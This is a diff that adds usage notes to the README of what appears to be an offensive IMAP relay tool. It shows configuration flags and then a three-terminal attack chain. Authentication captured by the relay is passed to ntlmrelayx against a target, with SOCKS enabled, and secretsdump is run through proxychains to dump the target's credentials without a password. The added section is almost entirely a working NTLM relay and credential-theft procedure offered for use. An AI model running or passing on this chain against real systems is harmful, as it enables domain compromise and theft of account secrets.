@@ -14,3 +14,14 @@ Key details:
     Includes detailed debug logging and handles disconnects, TLS errors, cancellation, and backend failures.
 
 
+The server can be configured with command-line options or environment variables:
+
+    imap_relay.py --host 0.0.0.0 --port 143 \
+      --relay-host 127.0.0.1 --relay-port 6666 \
+      --cert server.crt --key server.key --log-level INFO
+
+
+Example Usage:
+Terminal 1 sudo python3 relay.py
+Terminal 2 sudo python3 ntlmrelayx.py -t <protocol>://<target-ip> -debug -smb2support -socks -socks-address 127.0.0.1 -socks-port 1080
+Terminal 3 proxychains4 secretsdump.py domain/username@>target-ip> -no-pass
